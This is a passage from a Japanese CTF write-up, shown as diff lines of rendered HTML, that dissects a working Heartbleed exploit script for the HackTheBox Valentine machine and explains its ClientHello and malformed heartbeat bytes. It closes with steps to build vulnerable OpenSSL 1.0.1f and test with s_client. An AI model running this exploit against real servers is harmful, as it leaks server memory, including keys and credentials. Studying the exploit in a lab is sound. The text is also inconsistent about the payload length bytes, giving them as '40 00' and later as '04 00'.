+			<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">22</span> <span style="color:var(--astro-code-token-keyword)">and</span> <span style="color:var(--astro-code-token-function)">ord</span><span style="color:var(--astro-code-token-punctuation)">(pay[</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">])</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0E</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+				<span style="color:var(--astro-code-token-keyword)">break</span>
+                
+		<span style="color:var(--astro-code-token-comment)"># 4. exploitの送信</span>
+		<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Sending heartbeat request...'</span>
+		sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+		s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">send</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">create_hb</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">]))</span>
+		<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-function)">hit_hb</span><span style="color:var(--astro-code-token-punctuation)">(s,</span><span style="color:var(--astro-code-token-function)">create_hb</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">])):</span>
+			<span style="color:var(--astro-code-token-comment)">#Stop if vulnerable</span>
+			<span style="color:var(--astro-code-token-keyword)">break</span>
+
+<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-constant)">__name__</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-string-expression)">'__main__'</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+	<span style="color:var(--astro-code-token-function)">main</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+</code></pre>
+<h4 id="1引数の受け取り">1．引数の受け取り</h4>
+<p>引数なしの実行はできないようです。
+引数には、攻撃先のIPを指定する必要があります。</p>
+<h4 id="2各バージョンごとにコネクションを確立しcreate_hello関数を実行">2．各バージョンごとにコネクションを確立し、create_hello関数を実行</h4>
+<p>あらかじめ定義されているバージョンリストのそれぞれで<code>create_hello(version)</code>を実行しているようです。
+<code>create_hello(version)</code>については<a href="#create_hello%E9%96%A2%E6%95%B0">後述</a>します。</p>
+<h4 id="3なんやかんや応答チェック">3．なんやかんや応答チェック</h4>
+<p><code>recvmsg(s)</code> の中のそれぞれの値が、<code>typ == 22 and ord(pay[0]) == 0x0E</code>であればServerHelloを受信したものとして、ペイロードの送信に進みます。</p>
+<p><code>recvmsg(s)</code> についても<a href="#recvmsg%E9%96%A2%E6%95%B0">後述</a>します。</p>
+<h4 id="4-exploitの送信">4. exploitの送信</h4>
+<p>コネクションが確認できたら、<code>create_hb(version[i][1])</code>で攻撃パケットを送り込み、応答パケットの情報を表示します。</p>
+<p><code>create_hb(version[i][1])</code>についても<a href="#create_hb%E9%96%A2%E6%95%B0">後述</a>します。</p>
+<h3 id="create_hello関数">create_hello関数</h3>
+<p>では、各関数の処理を見てみます。</p>
+<p>最初はcreate_hello関数です。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">h2bin</span>(<span style="color:var(--astro-code-token-parameter)">x</span>):
+	<span style="color:var(--astro-code-token-keyword)">return</span> x<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">replace</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">' '</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">''</span><span style="color:var(--astro-code-token-punctuation)">).</span><span style="color:var(--astro-code-token-function)">replace</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'\n'</span><span style="color:var(--astro-code-token-punctuation)">, </span><span style="color:var(--astro-code-token-string-expression)">''</span><span style="color:var(--astro-code-token-punctuation)">).</span><span style="color:var(--astro-code-token-function)">decode</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'hex'</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+
+<span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">create_hello</span>(<span style="color:var(--astro-code-token-parameter)">version</span>):
+	hello <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">h2bin</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'16 '</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> version </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-string-expression)">' 00 dc 01 00 00 d8 '</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> version </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-string-expression)">''' 53</span>
+<span style="color:var(--astro-code-token-string-expression)">43 5b 90 9d 9b 72 0b bc  0c bc 2b 92 a8 48 97 cf</span>
+<span style="color:var(--astro-code-token-string-expression)">bd 39 04 cc 16 0a 85 03  90 9f 77 04 33 d4 de 00</span>
+<span style="color:var(--astro-code-token-string-expression)">00 66 c0 14 c0 0a c0 22  c0 21 00 39 00 38 00 88</span>
+<span style="color:var(--astro-code-token-string-expression)">00 87 c0 0f c0 05 00 35  00 84 c0 12 c0 08 c0 1c</span>
+<span style="color:var(--astro-code-token-string-expression)">c0 1b 00 16 00 13 c0 0d  c0 03 00 0a c0 13 c0 09</span>
+<span style="color:var(--astro-code-token-string-expression)">c0 1f c0 1e 00 33 00 32  00 9a 00 99 00 45 00 44</span>
+<span style="color:var(--astro-code-token-string-expression)">c0 0e c0 04 00 2f 00 96  00 41 c0 11 c0 07 c0 0c</span>
+<span style="color:var(--astro-code-token-string-expression)">c0 02 00 05 00 04 00 15  00 12 00 09 00 14 00 11</span>
+<span style="color:var(--astro-code-token-string-expression)">00 08 00 06 00 03 00 ff  01 00 00 49 00 0b 00 04</span>
+<span style="color:var(--astro-code-token-string-expression)">03 00 01 02 00 0a 00 34  00 32 00 0e 00 0d 00 19</span>
+<span style="color:var(--astro-code-token-string-expression)">00 0b 00 0c 00 18 00 09  00 0a 00 16 00 17 00 08</span>
+<span style="color:var(--astro-code-token-string-expression)">00 06 00 07 00 14 00 15  00 04 00 05 00 12 00 13</span>
+<span style="color:var(--astro-code-token-string-expression)">00 01 00 02 00 03 00 0f  00 10 00 11 00 23 00 00</span>
+<span style="color:var(--astro-code-token-string-expression)">00 0f 00 01 01</span>
+<span style="color:var(--astro-code-token-string-expression)">'''</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+	<span style="color:var(--astro-code-token-keyword)">return</span> hello
+</code></pre>
+<p>最終的に戻り値<code>hello</code>として返しているのは、以下のバイトコードをdecodeしたものでした。</p>
+<pre><code>16 03 00 00 dc 01 00 00 d8 03 00 53
+43 5b 90 9d 9b 72 0b bc  0c bc 2b 92 a8 48 97 cf
+bd 39 04 cc 16 0a 85 03  90 9f 77 04 33 d4 de 00
+00 66 c0 14 c0 0a c0 22  c0 21 00 39 00 38 00 88
+00 87 c0 0f c0 05 00 35  00 84 c0 12 c0 08 c0 1c
+c0 1b 00 16 00 13 c0 0d  c0 03 00 0a c0 13 c0 09
+c0 1f c0 1e 00 33 00 32  00 9a 00 99 00 45 00 44
+c0 0e c0 04 00 2f 00 96  00 41 c0 11 c0 07 c0 0c
+c0 02 00 05 00 04 00 15  00 12 00 09 00 14 00 11
+00 08 00 06 00 03 00 ff  01 00 00 49 00 0b 00 04
+03 00 01 02 00 0a 00 34  00 32 00 0e 00 0d 00 19
+00 0b 00 0c 00 18 00 09  00 0a 00 16 00 17 00 08
+00 06 00 07 00 14 00 15  00 04 00 05 00 12 00 13
+00 01 00 02 00 03 00 0f  00 10 00 11 00 23 00 00
+00 0f 00 01 01
+</code></pre>
+<p>これは、ClientHelloに使用するパケットデータを生成しています。
+ClientHelloは、新規のハンドシェイク時に必ず最初に送信されるデータです。</p>
+<p>そもそも、<strong>SSLのデータ（レコード）は、5バイトのレコードヘッダとそれに続くデータ</strong>で構成されます。
+参考：<a href="https://www.cisco.com/c/en/us/support/docs/security-vpn/secure-socket-layer-ssl/116181-technote-product-00.html">SSL Introduction with Sample Transaction and Packet Exchange - Cisco</a></p>
+<p>上記のデータでは、<code>16 03 00 00 dc</code>がレコードヘッダです。
+先頭の0x16は、<code>Type</code>が<code>Handshake (22, 0x16)</code>であることを示します。</p>
+<p>次に、<code>version</code>として挿入している2バイトは、<code>Record Version</code>を指します。
+<code>03 00</code>が指定されているので、<code>SSL Version 3 (SSLv3)</code>と解釈されます。</p>
+<p>そして最後の2バイトが<code>Length</code>で、レコードのサイズを指定しています。</p>
+<p>データ部に関しては、ClientHelloが送信する次のような情報が含まれているはずです。</p>
+<ol>
+<li>Version：クライアントがサポートする最良のバージョンです</li>
+<li>Random：32バイトで構成され、4バイトに時刻、28バイトにランダムに生成されたデータが保存されます</li>
+<li>SessionID：ClientHelloの場合は、SessionIDは空です</li>
+<li>Chiper Suites：クライアントが対応可能な暗号スイートが格納されます</li>
+<li>Conpression Methods：クライアントが対応している圧縮方法が指定されます</li>
+<li>Extentions：付加的なデータのための拡張が指定されます</li>
+</ol>
+<h3 id="recvmsg関数">recvmsg関数</h3>
+<p>生成したClientHelloを送り付けたので、ServerHelloが返却されてきます。</p>
+<p><code>recvmsg(s)</code>は、この情報を取得しています。
+この関数によって、次のような情報が表示されました。</p>
+<pre><code>Waiting for Server Hello...
+ ... received message: type = 22, ver = 0301, length = 66
+ ... received message: type = 22, ver = 0301, length = 885
+ ... received message: type = 22, ver = 0301, length = 331
+ ... received message: type = 22, ver = 0301, length = 4
+</code></pre>
+<p>ServerHelloの構造は、ClientHelloと同じです。
+レコードヘッダ部から、ハンドシェイクのTypeとSSLのバージョン、データ長を取得しています。</p>
+<p>しかし、ServerHelloの構造は、ClientHelloと同じですが、そのデータ部には、サーバ側で決定された情報が追加されます。（SessionIDなど）</p>
+<p>なお、ClientHelloでは、SSLのバージョンについて<code>03 00</code>を指定して送信していましたが、ServerHelloでは<code>03 01</code>が返ってきています。</p>
+<p>これは、<strong>サーバ側は必ずしもクライアントと同じバージョンに対応している必要はない</strong>ためです。
+サーバ側は、クライアント側が自信のバージョンに対応してくれることを期待し、応答を返します。</p>
+<p>これでコネクションが確立できることが分かったのですが、今回はSSLハンドシェイクを構築する必要はないので、データ部の中にServerHelloの完了を示す情報が確認されたタイミングでbreakしていますね。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-comment)"># Look for server hello done message.</span>
+	<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">22</span> <span style="color:var(--astro-code-token-keyword)">and</span> <span style="color:var(--astro-code-token-function)">ord</span><span style="color:var(--astro-code-token-punctuation)">(pay[</span><span style="color:var(--astro-code-token-constant)">0</span><span style="color:var(--astro-code-token-punctuation)">])</span> <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-keyword)">0x</span><span style="color:var(--astro-code-token-constant)">0E</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+		<span style="color:var(--astro-code-token-keyword)">break</span>
+</code></pre>
+<p>SSL接続が可能なことが確認されたため、最後はいよいよ攻撃性のハートビートパケットを送信してデータを抜き出します。</p>
+<h3 id="create_hb関数">create_hb関数</h3>
+<p>最後は攻撃パケットを送信する部分です。
+応答を確認しているhit_hb関数も一緒に見ていきます。</p>
+<pre class="astro-code" data-language="python" tabindex="0"><code class="language-python"><span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">create_hb</span>(<span style="color:var(--astro-code-token-parameter)">version</span>):
+	hb <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">h2bin</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">'18 '</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> version </span><span style="color:var(--astro-code-token-keyword)">+</span><span style="color:var(--astro-code-token-punctuation)"> </span><span style="color:var(--astro-code-token-string-expression)">' 00 03 01 40 00'</span><span style="color:var(--astro-code-token-punctuation)">)</span>
+	<span style="color:var(--astro-code-token-keyword)">return</span> hb
+
+<span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">hit_hb</span>(<span style="color:var(--astro-code-token-parameter)">s</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-parameter)">hb</span>):
+	s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">send</span><span style="color:var(--astro-code-token-punctuation)">(hb)</span>
+	<span style="color:var(--astro-code-token-keyword)">while</span> <span style="color:var(--astro-code-token-constant)">True</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+		typ<span style="color:var(--astro-code-token-punctuation)">,</span> ver<span style="color:var(--astro-code-token-punctuation)">,</span> pay <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">recvmsg</span><span style="color:var(--astro-code-token-punctuation)">(s)</span>
+		<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">is</span> <span style="color:var(--astro-code-token-constant)">None</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+			<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'No heartbeat response received, server likely not vulnerable'</span>
+			<span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">False</span>
+
+		<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">24</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+			<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Received heartbeat response:'</span>
+			<span style="color:var(--astro-code-token-function)">hexdump</span><span style="color:var(--astro-code-token-punctuation)">(pay)</span>
+			<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-function)">len</span><span style="color:var(--astro-code-token-punctuation)">(pay)</span> <span style="color:var(--astro-code-token-keyword)">&gt;</span> <span style="color:var(--astro-code-token-constant)">3</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+				<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'WARNING: server returned more data than it should - server is vulnerable!'</span>
+			<span style="color:var(--astro-code-token-keyword)">else</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+				<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Server processed malformed heartbeat, but did not return any extra data.'</span>
+			<span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">True</span>
+
+		<span style="color:var(--astro-code-token-keyword)">if</span> typ <span style="color:var(--astro-code-token-keyword)">==</span> <span style="color:var(--astro-code-token-constant)">21</span><span style="color:var(--astro-code-token-punctuation)">:</span>
+			<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Received alert:'</span>
+			<span style="color:var(--astro-code-token-function)">hexdump</span><span style="color:var(--astro-code-token-punctuation)">(pay)</span>
+			<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Server returned error, likely not vulnerable'</span>
+			<span style="color:var(--astro-code-token-keyword)">return</span> <span style="color:var(--astro-code-token-constant)">False</span>
+        
+<span style="color:var(--astro-code-token-keyword)">def</span> <span style="color:var(--astro-code-token-function)">main</span>():
+    ・・・
+		<span style="color:var(--astro-code-token-function)">print</span> <span style="color:var(--astro-code-token-string-expression)">'Sending heartbeat request...'</span>
+		sys<span style="color:var(--astro-code-token-punctuation)">.</span>stdout<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">flush</span><span style="color:var(--astro-code-token-punctuation)">()</span>
+		s<span style="color:var(--astro-code-token-punctuation)">.</span><span style="color:var(--astro-code-token-function)">send</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">create_hb</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">]))</span>
+		<span style="color:var(--astro-code-token-keyword)">if</span> <span style="color:var(--astro-code-token-function)">hit_hb</span><span style="color:var(--astro-code-token-punctuation)">(s,</span><span style="color:var(--astro-code-token-function)">create_hb</span><span style="color:var(--astro-code-token-punctuation)">(version[i][</span><span style="color:var(--astro-code-token-constant)">1</span><span style="color:var(--astro-code-token-punctuation)">])):</span>
+			<span style="color:var(--astro-code-token-comment)">#Stop if vulnerable</span>
+			<span style="color:var(--astro-code-token-keyword)">break</span>
+</code></pre>
+<p><code>s.send(create_hb(version[i][1]))</code>では、生成したハートビートのバイト列を送り付けてますね。</p>
+<p>送り付けているのは、<code>18 03 00 00 03 01 40 00</code>というバイト列です。
+内容としては、先のレコードヘッダとほぼ同じ構造です。</p>
+<p>先頭の<code>18</code>がheartbeat拡張であることを示し、<code>03 00</code>がSSL 3.0プロトコルを使用することを伝えます。</p>
+<p><code>00 03</code>は、以降のデータペイロードが3バイトであることを意味します。
+最後の<code>01 40 00</code>は、<a href="#OpenSSL%E3%81%AE%E5%95%8F%E9%A1%8C%E3%81%AE%E3%82%B3%E3%83%BC%E3%83%89%E3%82%92%E8%AA%AD%E3%82%93%E3%81%A7%E3%81%BF%E3%82%8B">OpenSSLの問題のコードを読んでみる</a>で説明した、HeartbeatのTypeとペイロード長です。</p>
+<p>先頭の1バイトが<code>01</code>なので、ハートビート要求パケットとなります。
+また、後半2バイトが<code>04 00</code>なので、サーバ側はこのハートビート要求が1KBであると誤認します。</p>
+<p>そして、応答を受け取るhit_hb関数ですが、これは特別なことはしていません。
+応答パケットのレコードヘッダから、正常にハートビート応答が返ってきたことが確認された場合にのみ、パケットをhexdump形式で出力しています。</p>
+<p>これで、Heartbleedの悪用によって、サーバ側の情報を抜き出すことに成功し、マシンの認証情報を抜き出すことができました！</p>
+<h2 id="おまけ脆弱なopensslをビルドする">おまけ：脆弱なOpenSSLをビルドする</h2>
+<p>ValentineはRetiredマシンなので、プレイするにはHackTheBoxの有料会員（月額1000円くらい）に登録する必要があります。</p>
+<p>ここでは、有料会員には登録したくないけどHeartbleedの検証は自分でやってみたいという方向けに、脆弱性のあるバージョンのOpenSSLを取得する方法についてまとめます。</p>
+<p>脆弱なバージョンのOpenSSLを取得するためには、古いバージョンのOSやDockerイメージを利用する方法や、古いバージョンのOpenSSLを直接ビルドする方法などがあると思います。</p>
+<p>今回は、古いバージョンのOpenSSLを直接ビルドする方法について紹介します。</p>
+<p>大まか流れとしては以下の通りです。</p>
+<ol>
+<li>安全な環境を用意する（僕は適当なDockerコンテナを使いました）</li>
+<li>OpenSSLのリポジトリをcloneしてくる</li>
+<li>OpenSSL_1_0_1fのタグでブランチを切る</li>
+<li>ビルドする</li>
+</ol>
+<p>とりあえず、適当に構築したDockerコンテナのtmpディレクトリにOpenSSLのリポジトリをcloneして、脆弱なバージョンのブランチに切り替えておきます。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">git</span> <span style="color:var(--astro-code-token-string)">clone</span> <span style="color:var(--astro-code-token-string)">https://github.com/openssl/openssl</span>
+<span style="color:var(--astro-code-token-function)">cd</span> <span style="color:var(--astro-code-token-string)">openssl</span>
+<span style="color:var(--astro-code-token-function)">git</span> <span style="color:var(--astro-code-token-string)">checkout</span> <span style="color:var(--astro-code-token-string)">-b</span> <span style="color:var(--astro-code-token-string)">tag</span> <span style="color:var(--astro-code-token-string)">refs/tags/OpenSSL_1_0_1f</span>
+</code></pre>
+<p>次にOpenSSLをビルドします。
+この際、僕の環境ではmanページのインストールに問題があったため、<code>make install_sw</code>でmanページのインストールを省略しました。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">./config</span> <span style="color:var(--astro-code-token-string)">--openssldir=/tmp</span>
+<span style="color:var(--astro-code-token-function)">make</span>
+<span style="color:var(--astro-code-token-function)">make</span> <span style="color:var(--astro-code-token-string)">install_sw</span>
+</code></pre>
+<p>ビルドが完了すると、appディレクトリにプログラムが配置されます。
+バージョンを確認すると、<code>OpenSSL 1.0.1f</code>が想定通りビルドされていることがわかります。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">root@3d6a898953b4:/tmp/openssl/apps#</span> <span style="color:var(--astro-code-token-string)">./openssl</span> <span style="color:var(--astro-code-token-string)">version</span>
+<span style="color:var(--astro-code-token-function)">OpenSSL</span> <span style="color:var(--astro-code-token-string)">1.0.1f</span> <span style="color:var(--astro-code-token-constant)">6</span> <span style="color:var(--astro-code-token-string)">Jan</span> <span style="color:var(--astro-code-token-constant)">2014</span>
+</code></pre>
+<p>これで、ローカルな環境でもHeartbleedのテストができるようになります。</p>
+<p>また、環境によっては、<code>error while loading shared libraries: libssl.so.3</code>というエラーでうまく実行できないかもしれません。</p>
+<p>その場合は、次のコマンドで解消します。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">ln</span> <span style="color:var(--astro-code-token-string)">-s</span> <span style="color:var(--astro-code-token-string)">libssl.so.3</span> <span style="color:var(--astro-code-token-string)">libssl.so</span>
+<span style="color:var(--astro-code-token-function)">ldconfig</span>
+</code></pre>
+<h2 id="おまけheartbeatリクエストとレスポンスを確認する">おまけ：Heartbeatリクエストとレスポンスを確認する</h2>
+<p>Heartbeat機能が存在する古いOpenSSLの<code>-tlsextdebug</code>を使用することで、被攻撃サーバがHeartbleedの脆弱性を持っているか確認することができます。</p>
+<p>以下は、そのコマンドと出力例です。
+<code>TLS server extension "heartbeat" (id=15), len=1</code>の行から、heartbeat拡張が稼働していることが分かります。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">./openssl</span> <span style="color:var(--astro-code-token-string)">s_client</span> <span style="color:var(--astro-code-token-string)">-connect</span> <span style="color:var(--astro-code-token-string)">10.10.10.79:443</span> <span style="color:var(--astro-code-token-string)">-tlsextdebug</span>
+
+<span style="color:var(--astro-code-token-function)">CONNECTED(00000003</span>)
+<span style="color:var(--astro-code-token-function)">TLS</span> <span style="color:var(--astro-code-token-string)">server</span> <span style="color:var(--astro-code-token-string)">extension</span> <span style="color:var(--astro-code-token-string-expression)">"renegotiation info"</span> (id=65281), len<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">1</span>
+<span style="color:var(--astro-code-token-function)">0001</span> <span style="color:var(--astro-code-token-string)">-</span> <span style="color:var(--astro-code-token-keyword)">&lt;</span><span style="color:var(--astro-code-token-string)">SPACES/NUL</span>S<span style="color:var(--astro-code-token-keyword)">&gt;</span>
+<span style="color:var(--astro-code-token-function)">TLS</span> <span style="color:var(--astro-code-token-string)">server</span> <span style="color:var(--astro-code-token-string)">extension</span> <span style="color:var(--astro-code-token-string-expression)">"EC point formats"</span> (id=11), len<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">4</span>
+<span style="color:var(--astro-code-token-function)">0000</span> <span style="color:var(--astro-code-token-string)">-</span> <span style="color:var(--astro-code-token-constant)">03</span> <span style="color:var(--astro-code-token-constant)">00</span> <span style="color:var(--astro-code-token-constant)">01</span> <span style="color:var(--astro-code-token-constant)">02</span>                                       <span style="color:var(--astro-code-token-string)">....</span>
+<span style="color:var(--astro-code-token-function)">TLS</span> <span style="color:var(--astro-code-token-string)">server</span> <span style="color:var(--astro-code-token-string)">extension</span> <span style="color:var(--astro-code-token-string-expression)">"session ticket"</span> (id=35), len<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">0</span>
+<span style="color:var(--astro-code-token-function)">TLS</span> <span style="color:var(--astro-code-token-string)">server</span> <span style="color:var(--astro-code-token-string)">extension</span> <span style="color:var(--astro-code-token-string-expression)">"heartbeat"</span> (id=15), len<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">1</span>
+<span style="color:var(--astro-code-token-function)">0000</span> <span style="color:var(--astro-code-token-string)">-</span> <span style="color:var(--astro-code-token-constant)">01</span>                                                <span style="color:var(--astro-code-token-string)">.</span>
+depth<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">0</span> <span style="color:var(--astro-code-token-function)">C</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">US,</span> <span style="color:var(--astro-code-token-string)">ST</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">FL,</span> <span style="color:var(--astro-code-token-string)">O</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">valentine.htb,</span> <span style="color:var(--astro-code-token-string)">CN</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">valentine.htb</span>
+<span style="color:var(--astro-code-token-function)">verify</span> <span style="color:var(--astro-code-token-string)">error:num=18:self</span> <span style="color:var(--astro-code-token-string)">signed</span> <span style="color:var(--astro-code-token-string)">certificate</span>
+<span style="color:var(--astro-code-token-function)">verify</span> <span style="color:var(--astro-code-token-string)">return:1</span>
+depth<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">0</span> <span style="color:var(--astro-code-token-function)">C</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">US,</span> <span style="color:var(--astro-code-token-string)">ST</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">FL,</span> <span style="color:var(--astro-code-token-string)">O</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">valentine.htb,</span> <span style="color:var(--astro-code-token-string)">CN</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">valentine.htb</span>
+<span style="color:var(--astro-code-token-function)">verify</span> <span style="color:var(--astro-code-token-string)">error:num=10:certificate</span> <span style="color:var(--astro-code-token-string)">has</span> <span style="color:var(--astro-code-token-string)">expired</span>
+notAfter<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">Feb</span>  <span style="color:var(--astro-code-token-function)">6</span> <span style="color:var(--astro-code-token-string)">00:45:25</span> <span style="color:var(--astro-code-token-constant)">2019</span> <span style="color:var(--astro-code-token-string)">GMT</span>
+<span style="color:var(--astro-code-token-function)">verify</span> <span style="color:var(--astro-code-token-string)">return:1</span>
+depth<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">0</span> <span style="color:var(--astro-code-token-function)">C</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">US,</span> <span style="color:var(--astro-code-token-string)">ST</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">FL,</span> <span style="color:var(--astro-code-token-string)">O</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">valentine.htb,</span> <span style="color:var(--astro-code-token-string)">CN</span> <span style="color:var(--astro-code-token-string)">=</span> <span style="color:var(--astro-code-token-string)">valentine.htb</span>
+notAfter<span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string)">Feb</span>  <span style="color:var(--astro-code-token-function)">6</span> <span style="color:var(--astro-code-token-string)">00:45:25</span> <span style="color:var(--astro-code-token-constant)">2019</span> <span style="color:var(--astro-code-token-string)">GMT</span>
+<span style="color:var(--astro-code-token-function)">verify</span> <span style="color:var(--astro-code-token-string)">return:1</span>
+<span style="color:var(--astro-code-token-function)">---</span>
+</code></pre>
+<p>また、<code>-msg</code>を付加することで、OpenSSLからHeartbleed要求を送信し、レスポンスを確認することができます 。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">./openssl</span> <span style="color:var(--astro-code-token-string)">s_client</span> <span style="color:var(--astro-code-token-string)">-connect</span> <span style="color:var(--astro-code-token-string)">10.10.10.79:443</span> <span style="color:var(--astro-code-token-string)">-tlsextdebug -msg</span>
+
+<span style="color:var(--astro-code-token-function)">---</span>
+<span style="color:var(--astro-code-token-function)">B</span>
+<span style="color:var(--astro-code-token-function)">HEARTBEATING</span>
